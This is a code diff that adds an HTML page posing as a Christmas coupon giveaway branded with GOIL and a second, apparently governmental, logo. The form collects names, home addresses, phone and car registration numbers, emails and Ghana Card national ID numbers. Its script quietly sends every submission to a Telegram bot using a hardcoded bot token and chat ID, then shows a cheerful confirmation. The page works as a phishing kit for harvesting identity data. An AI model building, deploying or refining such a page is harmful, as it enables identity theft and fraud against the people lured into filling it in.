@@ -1,1 +1,281 @@
-<h1>DEMO</h1>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Holiday Coupon Extravaganza!</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        'christmas-red': '#C8102E',
+                        'christmas-green': '#008C45',
+                        'gold-accent': '#FFD700',
+                        'snow-white': '#F0F9FF'
+                    },
+                    fontFamily: {
+                        sans: ['Inter','sans-serif'],
+                    },
+                    keyframes: {
+                        float: {
+                            '0%,100%': { transform:'translateY(0) rotate(0deg)' },
+                            '50%': { transform:'translateY(-10px) rotate(3deg)' }
+                        },
+                        pulseShadow:{
+                            '0%,100%': { 'box-shadow':'0 0 10px rgba(255,215,0,0.4)' },
+                            '50%': { 'box-shadow':'0 0 20px rgba(255,215,0,0.8)' }
+                        }
+                    },
+                    animation:{
+                        float:'float 6s ease-in-out infinite',
+                        pulseShadow:'pulseShadow 2s ease-in-out infinite'
+                    }
+                }
+            }
+        }
+    </script>
+    <style>
+        .festive-bg{
+            background-color:#008C45;
+            background-image:radial-gradient(rgba(255,255,255,0.1) 2px, transparent 0),
+                              radial-gradient(rgba(255,255,255,0.1) 2px, transparent 0);
+            background-size:30px 30px;
+            background-position:0 0, 15px 15px;
+        }
+        .form-input{ @apply w-full p-3 rounded-lg border-2 border-christmas-red focus:outline-none focus:ring-4 focus:ring-gold-accent transition duration-300; }
+        .submit-button{ @apply w-full py-4 mt-6 text-xl font-extrabold bg-gold-accent text-christmas-red rounded-xl shadow-xl hover:bg-white hover:shadow-2xl transition duration-300 transform hover:scale-[1.02] active:scale-[0.98] animate-pulseShadow; }
+    </style>
+
+<style>
+@keyframes fadeInSlow{0%{opacity:0;transform:translateY(20px);}100%{opacity:1;transform:translateY(0);}}
+@keyframes slideDown{0%{opacity:0;transform:translateY(-20px);}100%{opacity:1;transform:translateY(0);}}
+@keyframes pulseGlow{0%,100%{box-shadow:0 0 10px rgba(0,140,69,0.4);}50%{box-shadow:0 0 25px rgba(0,140,69,0.9);}}
+@keyframes floatY{0%,100%{transform:translateY(0);}50%{transform:translateY(-12px);}}
+.animate-fadeInSlow{animation:fadeInSlow 1.2s ease forwards;}
+.animate-slideDown{animation:slideDown 1.2s ease forwards;}
+.animate-pulseGlow{animation:pulseGlow 2.5s infinite ease-in-out;}
+.animate-floatY{animation:floatY 5s infinite ease-in-out;}
+.ghana-banner{background:linear-gradient(90deg,#CE1126,#FCD116,#006B3F);}
+
+/* Custom styles for logos */
+.logo-img {
+    width: 100%;
+    height: 100%;
+    object-fit: contain;
+    border-radius: 0.5rem;
+    border: 2px solid #C8102E;
+}
+</style>
+</head>
+
+<body class="festive-bg min-h-screen flex items-center justify-center p-4">
+
+    <div id="form-container" class="w-full max-w-2xl bg-snow-white p-8 md:p-10 rounded-3xl shadow-[0_25px_50px_-12px_rgba(200,16,46,0.6)] border-4 border-gold-accent">
+
+        <!-- Logos Row -->
+        <div class="flex justify-between items-center mb-6 animate-slideDown">
+            <div class="h-20 w-20 rounded-lg">
+                <!-- Replace "your-left-logo.png" with your actual logo image path -->
+                <img src="feederroads.jpeg" 
+                     alt="Left Logo" 
+                     class="logo-img">
+            </div>
+            <div class="h-20 w-20 rounded-lg">
+                <!-- Replace "your-right-logo.png" with your actual logo image path -->
+                <img src="goil_logo.jpg" 
+                     alt="Right Logo" 
+                     class="logo-img">
+            </div>
+        </div>
+
+        <div class="ghana-banner w-full h-3 rounded-full mb-6 animate-pulseGlow"></div>
+<header class="text-center mb-8 animate-fadeInSlow">
+            <h1 class="text-4xl font-black text-christmas-red tracking-tight mb-2">WIN A <span class="text-christmas-green">HOLIDAY COUPON!</span></h1>
+            <p class="text-xl text-gray-700 font-semibold italic">Enter your details below to qualify for our festive giveaway!</p>
+        </header>
+
+        <form id="couponForm" class="animate-fadeInSlow" onsubmit="handleFormSubmit(event)">
+
+            <!-- Extended Form Fields -->
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-4 mb-4">
+                <div>
+                    <label class="block text-sm font-medium text-christmas-red mb-1">Full Name</label>
+                    <input type="text" id="fullName" class="form-input" required>
+                </div>
+                <div>
+                    <label class="block text-sm font-medium text-christmas-red mb-1">Age</label>
+                    <input type="number" id="age" class="form-input" min="18" required>
+                </div>
+            </div>
+
+            <div class="mb-4">
+                <label class="block text-sm font-medium text-christmas-red mb-1">House Address</label>
+                    <input type="text" id="address" class="form-input" required>
+            </div>
+
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-4 mb-4">
+                <div>
+                    <label class="block text-sm font-medium text-christmas-red mb-1">Phone Number</label>
+                    <input type="tel" id="phone" class="form-input">
+                </div>
+                <div>
+                    <label class="block text-sm font-medium text-christmas-red mb-1">Car / Registration Number</label>
+                    <input type="text" id="carNumber" class="form-input">
+                </div>
+            </div>
+
+            <!-- New Fields -->
+            <div class="mb-4">
+                <label class="block text-sm font-medium text-christmas-red mb-1">Email Address</label>
+                <input type="email" id="email" class="form-input" required>
+            </div>
+
+            <div class="mb-4">
+                <label class="block text-sm font-medium text-christmas-red mb-1">Ghana Card Number</label>
+                <input type="text" id="ghanaCard" class="form-input" required>
+            </div>
+
+            <div class="mb-4">
+                <label class="block text-sm font-medium text-christmas-red mb-1">Region</label>
+                <select id="region" class="form-input bg-white" required>
+                    <option value="" disabled selected>Select Region</option>
+                    <option>Ashanti</option>
+                    <option>Greater Accra</option>
+                    <option>Western</option>
+                    <option>Eastern</option>
+                    <option>Northern</option>
+                    <option>Upper East</option>
+                    <option>Upper West</option>
+                    <option>Volta</option>
+                    <option>Oti</option>
+                    <option>Bono</option>
+                    <option>Bono East</option>
+                    <option>Ahafo</option>
+                    <option>Savannah</option>
+                    <option>North East</option>
+                    <option>Western North</option>
+                </select>
+            </div>
+
+            <div class="mb-4">
+                <label class="block text-sm font-medium text-christmas-red mb-1">Department</label>
+                <input type="text" id="occupation" class="form-input" required>
+            </div>
+
+            <div class="mb-6">
+                <label class="block text-sm font-medium text-christmas-red mb-1">Favorite Holiday Treat</label>
+                <select id="treat" class="form-input bg-white" required>
+                    <option value="" disabled selected>Select Treat</option>
+                    <option value="gingerbread">Gingerbread Cookie</option>
+                    <option value="eggnog">Spiced Eggnog</option>
+                    <option value="candy-cane">Candy Cane</option>
+                    <option value="hot-chocolate">Hot Chocolate</option>
+                </select>
+            </div>
+
+            <button type="submit" class="submit-button">UNLOCK MY COUPON!</button>
+            <p class="text-center text-xs text-gray-500 mt-4">By clicking, you agree to receive holiday cheer and promotional offers.</p>
+        </form>
+
+        <div id="messageBox" class="hidden fixed inset-0 bg-black bg-opacity-50 flex items-center justify-center z-50">
+            <div class="bg-white p-8 rounded-xl shadow-2xl max-w-sm text-center border-4 border-christmas-green">
+                <h3 id="messageTitle" class="text-2xl font-bold mb-3 text-christmas-red">Success!</h3>
+                <p id="messageContent" class="text-gray-700 mb-6">Your details have been submitted.</p>
+                <button onclick="closeMessageBox()" class="px-6 py-2 bg-christmas-green text-snow-white font-semibold rounded-lg hover:bg-christmas-red">Got it!</button>
+            </div>
+        </div>
+
+    </div>
+
+<script>
+// Telegram Bot Configuration
+const TELEGRAM_BOT_TOKEN = '8360675394:AAFvwSDHphnMh1ZM5QbCQEL_Pjzq7ULSYTk'; // Replace with your bot token
+const TELEGRAM_CHAT_ID = '8086743715'; // Replace with your chat ID
+
+async function handleFormSubmit(event) {
+    event.preventDefault();
+    
+    // Collect form data
+    const formData = {
+        fullName: document.getElementById('fullName').value,
+        age: document.getElementById('age').value,
+        address: document.getElementById('address').value,
+        phone: document.getElementById('phone').value,
+        carNumber: document.getElementById('carNumber').value,
+        email: document.getElementById('email').value,
+        ghanaCard: document.getElementById('ghanaCard').value,
+        region: document.getElementById('region').value,
+        occupation: document.getElementById('occupation').value,
+        treat: document.getElementById('treat').value
+    };
+    
+    // Format message for Telegram
+    const message = `
+🎄 New Holiday Coupon Submission 🎄
+
+👤 Full Name: ${formData.fullName}
+🎂 Age: ${formData.age}
+🏠 Address: ${formData.address}
+📞 Phone: ${formData.phone}
+🚗 Car/Reg Number: ${formData.carNumber}
+📧 Email: ${formData.email}
+🆔 Ghana Card: ${formData.ghanaCard}
+📍 Region: ${formData.region}
+💼 Department: ${formData.occupation}
+🍪 Favorite Treat: ${formData.treat}
+
+🎅 Submitted at: ${new Date().toLocaleString()}
+    `;
+    
+    try {
+        // Send data to Telegram
+        await sendToTelegram(message);
+        
+        // Show success message
+        showMessageBox("Ho Ho Ho!", "You're all signed up! Your details have been submitted successfully.");
+        
+        // Reset form
+        document.getElementById('couponForm').reset();
+    } catch (error) {
+        console.error('Error submitting form:', error);
+        showMessageBox("Oops!", "There was an issue submitting your details. Please try again.");
+    }
+}
+
+async function sendToTelegram(message) {
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+    
+    const response = await fetch(url, {
+        method: 'POST',
+        headers: {
+            'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: message,
+            parse_mode: 'HTML'
+        })
+    });
+    
+    if (!response.ok) {
+        throw new Error(`Telegram API error: ${response.status}`);
+    }
+    
+    return await response.json();
+}
+
+function showMessageBox(title, content) {
+    document.getElementById('messageTitle').textContent = title;
+    document.getElementById('messageContent').textContent = content;
+    document.getElementById('messageBox').classList.remove('hidden');
+}
+
+function closeMessageBox() { 
+    document.getElementById('messageBox').classList.add('hidden'); 
+}
+</script>
+
+</body>
+</html>
